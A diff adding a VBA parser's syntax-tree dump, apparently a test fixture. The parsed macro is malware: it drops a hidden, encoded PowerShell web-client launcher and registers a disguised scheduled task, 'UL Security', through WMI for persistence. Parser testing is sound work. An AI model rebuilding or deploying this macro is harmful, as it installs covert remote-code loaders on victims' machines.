+                    value: '        <DaysInterval>1</DaysInterval>'
+            set: false
+            explicit_let: false
+        - line: 76
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "     </ScheduleByDay>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"     </ScheduleByDay>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '     </ScheduleByDay>'
+            set: false
+            explicit_let: false
+        - line: 77
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    </CalendarTrigger>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    </CalendarTrigger>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    </CalendarTrigger>'
+            set: false
+            explicit_let: false
+        - line: 78
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  </Triggers>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  </Triggers>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  </Triggers>'
+            set: false
+            explicit_let: false
+        - line: 79
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  <Principals>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  <Principals>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  <Principals>'
+            set: false
+            explicit_let: false
+        - line: 80
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Principal id='Author'>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Principal id=''Author''>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Principal id=''Author''>'
+            set: false
+            explicit_let: false
+        - line: 81
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <UserId>GLOBAL\" + Environ("username") + "</UserId>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St + "      <UserId>GLOBAL\" + Environ("username")
+                  kind:
+                    type: binary
+                    operator: +
+                    left:
+                      source: St + "      <UserId>GLOBAL\"
+                      kind:
+                        type: binary
+                        operator: +
+                        left:
+                          source: St
+                          kind:
+                            type: identifier
+                            name: St
+                        right:
+                          source: '"      <UserId>GLOBAL\"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: '      <UserId>GLOBAL\'
+                    right:
+                      source: Environ("username")
+                      kind:
+                        type: call
+                        callee:
+                          source: Environ
+                          kind:
+                            type: identifier
+                            name: Environ
+                        args:
+                        - name: null
+                          value:
+                            source: '"username"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: username
+                right:
+                  source: '"</UserId>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: </UserId>
+            set: false
+            explicit_let: false
+        - line: 82
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <LogonType>InteractiveToken</LogonType>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <LogonType>InteractiveToken</LogonType>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <LogonType>InteractiveToken</LogonType>'
+            set: false
+            explicit_let: false
+        - line: 83
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <RunLevel>LeastPrivilege</RunLevel>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <RunLevel>LeastPrivilege</RunLevel>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <RunLevel>LeastPrivilege</RunLevel>'
+            set: false
+            explicit_let: false
+        - line: 84
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    </Principal>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    </Principal>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    </Principal>'
+            set: false
+            explicit_let: false
+        - line: 85
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  </Principals>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  </Principals>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  </Principals>'
+            set: false
+            explicit_let: false
+        - line: 86
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  <Settings>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  <Settings>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  <Settings>'
+            set: false
+            explicit_let: false
+        - line: 87
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>'
+            set: false
+            explicit_let: false
+        - line: 88
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>'
+            set: false
+            explicit_let: false
+        - line: 89
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>'
+            set: false
+            explicit_let: false
+        - line: 90
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <AllowHardTerminate>true</AllowHardTerminate>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <AllowHardTerminate>true</AllowHardTerminate>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <AllowHardTerminate>true</AllowHardTerminate>'
+            set: false
+            explicit_let: false
+        - line: 91
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <StartWhenAvailable>false</StartWhenAvailable>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <StartWhenAvailable>false</StartWhenAvailable>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <StartWhenAvailable>false</StartWhenAvailable>'
+            set: false
+            explicit_let: false
+        - line: 92
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>'
+            set: false
+            explicit_let: false
+        - line: 93
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <IdleSettings>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <IdleSettings>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <IdleSettings>'
+            set: false
+            explicit_let: false
+        - line: 94
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <StopOnIdleEnd>true</StopOnIdleEnd>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <StopOnIdleEnd>true</StopOnIdleEnd>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <StopOnIdleEnd>true</StopOnIdleEnd>'
+            set: false
+            explicit_let: false
+        - line: 95
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <RestartOnIdle>false</RestartOnIdle>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <RestartOnIdle>false</RestartOnIdle>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <RestartOnIdle>false</RestartOnIdle>'
+            set: false
+            explicit_let: false
+        - line: 96
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    </IdleSettings>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    </IdleSettings>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    </IdleSettings>'
+            set: false
+            explicit_let: false
+        - line: 97
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <AllowStartOnDemand>true</AllowStartOnDemand>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <AllowStartOnDemand>true</AllowStartOnDemand>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <AllowStartOnDemand>true</AllowStartOnDemand>'
+            set: false
+            explicit_let: false
+        - line: 98
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Enabled>true</Enabled>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Enabled>true</Enabled>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Enabled>true</Enabled>'
+            set: false
+            explicit_let: false
+        - line: 99
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Hidden>false</Hidden>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Hidden>false</Hidden>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Hidden>false</Hidden>'
+            set: false
+            explicit_let: false
+        - line: 100
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <RunOnlyIfIdle>false</RunOnlyIfIdle>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <RunOnlyIfIdle>false</RunOnlyIfIdle>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <RunOnlyIfIdle>false</RunOnlyIfIdle>'
+            set: false
+            explicit_let: false
+        - line: 101
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <WakeToRun>false</WakeToRun>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <WakeToRun>false</WakeToRun>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <WakeToRun>false</WakeToRun>'
+            set: false
+            explicit_let: false
+        - line: 102
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>'
+            set: false
+            explicit_let: false
+        - line: 103
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Priority>7</Priority>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Priority>7</Priority>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Priority>7</Priority>'
+            set: false
+            explicit_let: false
+        - line: 104
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  </Settings>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  </Settings>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  </Settings>'
+            set: false
+            explicit_let: false
+        - line: 105
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  <Actions Context='Author'>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  <Actions Context=''Author''>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  <Actions Context=''Author''>'
+            set: false
+            explicit_let: false
+        - line: 106
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    <Exec>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    <Exec>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    <Exec>'
+            set: false
+            explicit_let: false
+        - line: 107
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <Command>powershell.exe</Command>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <Command>powershell.exe</Command>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <Command>powershell.exe</Command>'
+            set: false
+            explicit_let: false
+        - line: 108
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\Users\Public\UL.ps1</Arguments>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\Users\Public\UL.ps1</Arguments>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\Users\Public\UL.ps1</Arguments>'
+            set: false
+            explicit_let: false
+        - line: 109
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "    </Exec>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"    </Exec>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '    </Exec>'
+            set: false
+            explicit_let: false
+        - line: 110
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "  </Actions>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"  </Actions>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '  </Actions>'
+            set: false
+            explicit_let: false
+        - line: 111
+          kind:
+            type: assignment
+            target:
+              source: St
+              kind:
+                type: identifier
+                name: St
+            value:
+              source: St + "</Task>"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"</Task>"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: </Task>
+            set: false
+            explicit_let: false
+        - line: 113
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: fso
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+        - line: 114
+          kind:
+            type: assignment
+            target:
+              source: fso
+              kind:
+                type: identifier
+                name: fso
+            value:
+              source: CreateObject("Scripting.FileSystemObject")
+              kind:
+                type: call
+                callee:
+                  source: CreateObject
+                  kind:
+                    type: identifier
+                    name: CreateObject
+                args:
+                - name: null
+                  value:
+                    source: '"Scripting.FileSystemObject"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: Scripting.FileSystemObject
+            set: true
+            explicit_let: false
+        - line: 115
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Fileout
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+        - line: 116
+          kind:
+            type: assignment
+            target:
+              source: Fileout
+              kind:
+                type: identifier
+                name: Fileout
+            value:
+              source: fso.CreateTextFile("C:\Users\Public\config.xml", True, True)
+              kind:
+                type: call
+                callee:
+                  source: fso.CreateTextFile
+                  kind:
+                    type: member
+                    target:
+                      source: fso
+                      kind:
+                        type: identifier
+                        name: fso
+                    member: CreateTextFile
+                args:
+                - name: null
+                  value:
+                    source: '"C:\Users\Public\config.xml"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: C:\Users\Public\config.xml
+                - name: null
+                  value:
+                    source: 'True'
+                    kind:
+                      type: literal
+                      literal: boolean
+                      value: 'True'
+                - name: null
+                  value:
+                    source: 'True'
+                    kind:
+                      type: literal
+                      literal: boolean
+                      value: 'True'
+            set: true
+            explicit_let: false
+        - line: 117
+          kind:
+            type: call
+            callee:
+              source: Fileout.Write
+              kind:
+                type: member
+                target:
+                  source: Fileout
+                  kind:
+                    type: identifier
+                    name: Fileout
+                member: Write
+            args:
+            - source: St
+              kind:
+                type: identifier
+                name: St
+            explicit_call: false
+        - line: 118
+          kind:
+            type: call
+            callee:
+              source: Fileout.Close
+              kind:
+                type: member
+                target:
+                  source: Fileout
+                  kind:
+                    type: identifier
+                    name: Fileout
+                member: Close
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 124
+        end_line: 138
+        name: Persist
+        kind: function
+        visibility: public
+        is_static: false
+        parameters: []
+        return_type: Variant
+        body:
+        - line: 125
+          kind:
+            type: declaration
+            visibility: default
+            keyword: const
+            declarators:
+            - name: HIDDEN_WINDOW
+              dimensions: null
+              with_events: false
+              new: false
+              typ: null
+              value:
+                source: '0'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '0'
+        - line: 126
+          kind:
+            type: assignment
+            target:
+              source: strComputer
+              kind:
+                type: identifier
+                name: strComputer
+            value:
+              source: '"."'
+              kind:
+                type: literal
+                literal: string
+                value: .
+            set: false
+            explicit_let: false
+        - line: 127
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: tempVar
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 128
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: goToHell
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 129
+          kind:
+            type: assignment
+            target:
+              source: tempVar
+              kind:
+                type: identifier
+                name: tempVar
+            value:
+              source: '"hey baby"'
+              kind:
+                type: literal
+                literal: string
+                value: hey baby
+            set: false
+            explicit_let: false
+        - line: 130
+          kind:
+            type: assignment
+            target:
+              source: objWMIService
+              kind:
+                type: identifier
+                name: objWMIService
+            value:
+              source: GetObject("winmgmts:\\" & strComputer & "\root\cimv2")
+              kind:
+                type: call
+                callee:
+                  source: GetObject
+                  kind:
+                    type: identifier
+                    name: GetObject
+                args:
+                - name: null
+                  value:
+                    source: '"winmgmts:\\" & strComputer & "\root\cimv2"'
+                    kind:
+                      type: binary
+                      operator: '&'
+                      left:
+                        source: '"winmgmts:\\" & strComputer'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"winmgmts:\\"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: winmgmts:\\
+                          right:
+                            source: strComputer
+                            kind:
+                              type: identifier
+                              name: strComputer
+                      right:
+                        source: '"\root\cimv2"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: \root\cimv2
+            set: true
+            explicit_let: false
+        - line: 132
+          kind:
+            type: assignment
+            target:
+              source: objStartup
+              kind:
+                type: identifier
+                name: objStartup
+            value:
+              source: objWMIService.Get("Win32_ProcessStartup")
+              kind:
+                type: call
+                callee:
+                  source: objWMIService.Get
+                  kind:
+                    type: member
+                    target:
+                      source: objWMIService
+                      kind:
+                        type: identifier
+                        name: objWMIService
+                    member: Get
+                args:
+                - name: null
+                  value:
+                    source: '"Win32_ProcessStartup"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: Win32_ProcessStartup
+            set: true
+            explicit_let: false
+        - line: 133
+          kind:
+            type: assignment
+            target:
+              source: objConfig
+              kind:
+                type: identifier
+                name: objConfig
+            value:
+              source: objStartup.SpawnInstance_
+              kind:
+                type: member
+                target:
+                  source: objStartup
+                  kind:
+                    type: identifier
+                    name: objStartup
+                member: SpawnInstance_
+            set: true
+            explicit_let: false
+        - line: 134
+          kind:
+            type: assignment
+            target:
+              source: objConfig.ShowWindow
+              kind:
+                type: member
+                target:
+                  source: objConfig
+                  kind:
+                    type: identifier
+                    name: objConfig
+                member: ShowWindow
+            value:
+              source: HIDDEN_WINDOW
+              kind:
+                type: identifier
+                name: HIDDEN_WINDOW
+            set: false
+            explicit_let: false
+        - line: 135
+          kind:
+            type: assignment
+            target:
+              source: objProcess
+              kind:
+                type: identifier
+                name: objProcess
+            value:
+              source: GetObject("winmgmts:\\" & strComputer & "\root\cimv2:Win32_Process")
+              kind:
+                type: call
+                callee:
+                  source: GetObject
+                  kind:
+                    type: identifier
+                    name: GetObject
+                args:
+                - name: null
+                  value:
+                    source: '"winmgmts:\\" & strComputer & "\root\cimv2:Win32_Process"'
+                    kind:
+                      type: binary
+                      operator: '&'
+                      left:
+                        source: '"winmgmts:\\" & strComputer'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"winmgmts:\\"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: winmgmts:\\
+                          right:
+                            source: strComputer
+                            kind:
+                              type: identifier
+                              name: strComputer
+                      right:
+                        source: '"\root\cimv2:Win32_Process"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: \root\cimv2:Win32_Process
+            set: true
+            explicit_let: false
+        - line: 136
+          kind:
+            type: call
+            callee:
+              source: objProcess.Create
+              kind:
+                type: member
+                target:
+                  source: objProcess
+                  kind:
+                    type: identifier
+                    name: objProcess
+                member: Create
+            args:
+            - source: '"Powershell.exe -ep Bypass -WindowStyle Hidden -nop -noexit -c Invoke-Command -ScriptBlock { schtasks /create /XML C:\Users\Public\config.xml /TN ''UL Security''}"'
+              kind:
+                type: literal
+                literal: string
+                value: Powershell.exe -ep Bypass -WindowStyle Hidden -nop -noexit -c Invoke-Command -ScriptBlock { schtasks /create /XML C:\Users\Public\config.xml /TN 'UL Security'}
+            - source: 'Null'
+              kind:
+                type: literal
+                literal: 'null'
+                value: 'Null'
+            - source: objConfig
+              kind:
+                type: identifier
+                name: objConfig
+            - source: intProcessID
+              kind:
+                type: identifier
+                name: intProcessID
+            explicit_call: false
+    diagnostics: []
+  expressions:
+  - line: 3
+    context: call.callee
+    expression:
+      source: Debugging
+      kind:
+        type: identifier
+        name: Debugging
+  - line: 4
+    context: call.callee
+    expression:
+      source: Persist
+      kind:
+        type: identifier
+        name: Persist
+  - line: 5
+    context: call.callee
+    expression:
+      source: XML
+      kind:
+        type: identifier
+        name: XML
+  - line: 9
+    context: call.callee
+    expression:
+      source: Debugging
+      kind:
+        type: identifier
+        name: Debugging
+  - line: 10
+    context: call.callee
+    expression:
+      source: Persist
+      kind:
+        type: identifier
+        name: Persist
+  - line: 11
+    context: call.callee
+    expression:
+      source: XML
+      kind:
+        type: identifier
+        name: XML
+  - line: 18
+    context: assignment.target
+    expression:
+      source: fso
+      kind:
+        type: identifier
+        name: fso
+  - line: 18
+    context: assignment.value
+    expression:
+      source: CreateObject("Scripting.FileSystemObject")
+      kind:
+        type: call
+        callee:
+          source: CreateObject
+          kind:
+            type: identifier
+            name: CreateObject
+        args:
+        - name: null
+          value:
+            source: '"Scripting.FileSystemObject"'
+            kind:
+              type: literal
+              literal: string
+              value: Scripting.FileSystemObject
+  - line: 20
+    context: assignment.target
+    expression:
+      source: Fileout
+      kind:
+        type: identifier
+        name: Fileout
+  - line: 20
+    context: assignment.value
+    expression:
+      source: fso.CreateTextFile("C:\Users\Public\UL.ps1", True, True)
+      kind:
+        type: call
+        callee:
+          source: fso.CreateTextFile
+          kind:
+            type: member
+            target:
+              source: fso
+              kind:
+                type: identifier
+                name: fso
+            member: CreateTextFile
+        args:
+        - name: null
+          value:
+            source: '"C:\Users\Public\UL.ps1"'
+            kind:
+              type: literal
+              literal: string
+              value: C:\Users\Public\UL.ps1
+        - name: null
+          value:
+            source: 'True'
+            kind:
+              type: literal
+              literal: boolean
+              value: 'True'
+        - name: null
+          value:
+            source: 'True'
+            kind:
+              type: literal
+              literal: boolean
+              value: 'True'
+  - line: 23
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 23
+    context: assignment.value
+    expression:
+      source: '"powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3"'
+      kind:
+        type: literal
+        literal: string
+        value: powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3
+  - line: 24
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 24
+    context: assignment.value
+    expression:
+      source: Str + "AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE"'
+          kind:
+            type: literal
+            literal: string
+            value: AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE
+  - line: 25
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 25
+    context: assignment.value
+    expression:
+      source: Str + "0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A"'
+          kind:
+            type: literal
+            literal: string
+            value: 0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A
+  - line: 26
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 26
+    context: assignment.value
+    expression:
+      source: Str + "JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw"'
+          kind:
+            type: literal
+            literal: string
+            value: JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw
+  - line: 27
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 27
+    context: assignment.value
+    expression:
+      source: Str + "B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU"'
+          kind:
+            type: literal
+            literal: string
+            value: B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU
